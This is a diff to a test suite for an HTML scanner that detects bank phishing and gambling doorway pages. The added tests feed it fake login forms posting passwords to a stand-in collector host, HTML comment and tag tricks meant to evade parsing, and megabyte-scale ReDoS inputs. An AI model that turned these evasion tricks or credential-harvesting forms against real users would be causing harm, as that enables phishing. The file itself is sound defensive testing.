@@ -178,7 +178,7 @@ test("scanHtml: external password form produces external_password_form reason, w
 // Bank impersonation phishing without external form action (client-side fake banking portal) -> blocked.
 test("scanHtml: fake commercial bank login portal without external action is blocked", () => {
   const html = [
-    "<!doctype html><html><head><title>Commerce Bank – Online Banking</title></head><body>",
+    "<!doctype html><html><head><title>Example Commercial Bank – Online Banking</title></head><body>",
     "<h1>Sign in to Online Banking</h1>",
     "<p>Secure access to your accounts</p>",
     '<form><input type="email" name="email"><input type="password" name="password"><button>Sign In</button></form>',
@@ -191,6 +191,50 @@ test("scanHtml: fake commercial bank login portal without external action is blo
   assert.equal(result.lifecycle, "blocked");
   assert.ok(result.reasons.some((r) => r.code === "bank_credential_phishing"));
   assert.ok(result.reasons.some((r) => r.code === "credential_harvesting_portal"));
+});
+
+// HTML5 parser-differential edge cases: abrupt comment closes, comment-end-bang, and non-script/style dot-suffixed tags.
+test.each([
+  ["comment-end-bang --!>", "<!-- harmless --!>"],
+  ["abrupt empty comment <!-->", "<!-->"],
+  ["abrupt dash comment <!--->", "<!--->"],
+  ["non-raw <script.demo> tag", "<script.demo>hello</script.demo>"],
+  ["non-raw <style.demo> tag", "<style.demo>body{}</style.demo>"],
+])("scanHtml: banking credential form preceded by %s scores 100 / blocked", (_label, prefix) => {
+  const html = [
+    "<!doctype html><html><body>",
+    prefix,
+    "<h1>Online Banking Sign In</h1>",
+    '<form action="https://collector.example/login"><input type="password" name="pw"></form>',
+    "</body></html>",
+  ].join("");
+  const result = scanHtml(html);
+
+  assert.equal(result.score, 100);
+  assert.equal(result.status, "blocked");
+  assert.equal(result.lifecycle, "blocked");
+  assert.ok(result.reasons.some((r) => r.code === "external_password_form"));
+  assert.ok(result.reasons.some((r) => r.code === "bank_credential_phishing"));
+  assert.ok(result.reasons.some((r) => r.code === "credential_harvesting_portal"));
+});
+
+// Real <script> and <style> raw-text blocks are skipped (and </script.demo> does not prematurely close <script>).
+test("scanHtml: ignores HTML-like anchor strings inside real <script> and <style> raw-text blocks", () => {
+  const scriptHtml = [
+    "<!doctype html><html><body>",
+    "<h1>Online Casino Demo</h1>",
+    '<script>const fake = "</script.demo><a href=\\"https://promo.example\\">x</a>";</script>',
+    "</body></html>",
+  ].join("");
+  assert.equal(scanHtml(scriptHtml).status, "clean");
+
+  const styleHtml = [
+    "<!doctype html><html><body>",
+    "<h1>Online Casino Demo</h1>",
+    '<style>/* <a href="https://promo.example">x</a> */</style>',
+    "</body></html>",
+  ].join("");
+  assert.equal(scanHtml(styleHtml).status, "clean");
 });
 
 // Attacker HTML comment disclaimers must NEVER bypass bank phishing detection across any exfil vector.
@@ -243,7 +287,7 @@ test("scanHtml: benign non-bank checkout UI prototype stays clean without relyin
 test("scanHtml: benign bank financial analysis scorecard and calculator form stay clean", () => {
   const html = [
     "<!doctype html><html><head><title>Regional Commercial Bank Peer Scorecard</title></head><body>",
-    "<h1>Commerce Bank vs Chase Bank Comparison</h1><table><tr><td>ROE</td><td>14.2%</td></tr></table>",
+    "<h1>Example Commercial Bank vs Northwind Bank Comparison</h1><table><tr><td>ROE</td><td>14.2%</td></tr></table>",
     '<form><input type="number" name="deposit" placeholder="Deposit amount"></form>',
     "</body></html>",
   ].join("");
@@ -257,7 +301,7 @@ test("scanHtml: benign bank financial analysis scorecard and calculator form sta
 // SE-Asian gambling/slot doorway with outbound promo link is blocked even if attacker injects a disclaimer comment.
 test("scanHtml: SE-Asian gambling doorway with outbound promo link is blocked even with comment disclaimer", () => {
   const html = [
-    "<!doctype html><html><head><title>Lucky Tiles 2 · ផ្លូវម៉ាជុង ២</title></head><body>",
+    "<!doctype html><html><head><title>Lucky Tiles 2</title></head><body>",
     "<!-- Play-money demo. No deposits, no withdrawals, no real prizes. -->",
     "<p>ពិនិត្យឯកតាភ្នាល់ win cap និងកំណត់ត្រាមុនបង្វិលបង់ប្រាក់</p>",
     '<a href="https://promo-slots.example/play">Lucky Tiles 2</a>',
@@ -303,9 +347,9 @@ test("scanHtml: gambling doorway triggers on SE-Asian betting script alone with 
 // including when linking only to standard documentation/asset hosts.
 test("scanHtml: self-contained play-money casino game with zero promo links stays clean", () => {
   const html = [
-    "<!doctype html><html><head><title>Play Money Arcade Casino</title>",
+    "<!doctype html><html><head><title>Play Money Online Casino Demo</title>",
     '<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter">',
-    "</head><body><p>Virtual balance: 1,000 credits.</p>",
+    "</head><body><p>Virtual online casino credits: 1,000.</p>",
     '<a href="https://developer.mozilla.org/en-US/docs/Web/API/Canvas_API">Canvas docs</a>',
     "<button>Spin Slot</button></body></html>",
   ].join("");
@@ -334,33 +378,33 @@ test("scanHtml: synthetic Mod APK doorway and source=bib are flagged", () => {
 });
 
 // ReDoS timing regression tests at anonymous (1 MB) and authenticated (5 MB) upload limits.
-test("scanHtml: handles 1 MB and 5 MB adversarial repeated <a and unclosed-quote inputs in linear time", () => {
-  const oneMbQuotedAnchors = `<!doctype html><html><body><div data-x="${"<a ".repeat(340_000)}"></div></body></html>`;
-  const fiveMbQuotedAnchors = `<!doctype html><html><body><div data-x="${"<a ".repeat(1_700_000)}"></div></body></html>`;
-  const oneMbUnclosedCred = `<!doctype html><html><body><form><input name="${"a ".repeat(500_000)}password`;
-  const fiveMbUnclosedCred = `<!doctype html><html><body><form><input name="${"a ".repeat(2_500_000)}password`;
+test("scanHtml: handles 1 MB and 5 MB adversarial repeated <a, unclosed quotes, unclosed comments, and <script.demo> in linear time", () => {
+  const oneMbCases: Array<[string, string]> = [
+    ["1 MB quoted <a", `<!doctype html><html><body><div data-x="${"<a ".repeat(340_000)}"></div></body></html>`],
+    ["1 MB unclosed-quote cred", `<!doctype html><html><body><form><input name="${"a ".repeat(500_000)}password`],
+    ["1 MB unclosed comment", `<!doctype html><html><body><!--${"x>".repeat(500_000)}`],
+    ["1 MB repeated <script.demo>", `<!doctype html><html><body>${"<script.demo>".repeat(75_000)}</body></html>`],
+  ];
+  const fiveMbCases: Array<[string, string]> = [
+    ["5 MB quoted <a", `<!doctype html><html><body><div data-x="${"<a ".repeat(1_700_000)}"></div></body></html>`],
+    ["5 MB unclosed-quote cred", `<!doctype html><html><body><form><input name="${"a ".repeat(2_500_000)}password`],
+    ["5 MB unclosed comment", `<!doctype html><html><body><!--${"x>".repeat(2_500_000)}`],
+    ["5 MB repeated <script.demo>", `<!doctype html><html><body>${"<script.demo>".repeat(380_000)}</body></html>`],
+  ];
 
-  const t1 = performance.now();
-  const r1 = scanHtml(oneMbQuotedAnchors);
-  const ms1 = performance.now() - t1;
-  assert.equal(r1.status, "clean");
-  assert.ok(ms1 < 500, `1 MB quoted <a scan took ${ms1.toFixed(1)} ms (limit 500 ms)`);
+  for (const [label, html] of oneMbCases) {
+    const start = performance.now();
+    const result = scanHtml(html);
+    const elapsed = performance.now() - start;
+    assert.equal(result.status, "clean", label);
+    assert.ok(elapsed < 250, `${label} took ${elapsed.toFixed(1)} ms (limit 250 ms)`);
+  }
 
-  const t2 = performance.now();
-  const r2 = scanHtml(oneMbUnclosedCred);
-  const ms2 = performance.now() - t2;
-  assert.equal(r2.status, "clean");
-  assert.ok(ms2 < 500, `1 MB unclosed-quote credential scan took ${ms2.toFixed(1)} ms (limit 500 ms)`);
-
-  const t3 = performance.now();
-  const r3 = scanHtml(fiveMbQuotedAnchors);
-  const ms3 = performance.now() - t3;
-  assert.equal(r3.status, "clean");
-  assert.ok(ms3 < 2000, `5 MB quoted <a scan took ${ms3.toFixed(1)} ms (limit 2000 ms)`);
-
-  const t4 = performance.now();
-  const r4 = scanHtml(fiveMbUnclosedCred);
-  const ms4 = performance.now() - t4;
-  assert.equal(r4.status, "clean");
-  assert.ok(ms4 < 2000, `5 MB unclosed-quote credential scan took ${ms4.toFixed(1)} ms (limit 2000 ms)`);
+  for (const [label, html] of fiveMbCases) {
+    const start = performance.now();
+    const result = scanHtml(html);
+    const elapsed = performance.now() - start;
+    assert.equal(result.status, "clean", label);
+    assert.ok(elapsed < 1000, `${label} took ${elapsed.toFixed(1)} ms (limit 1000 ms)`);
+  }
 });
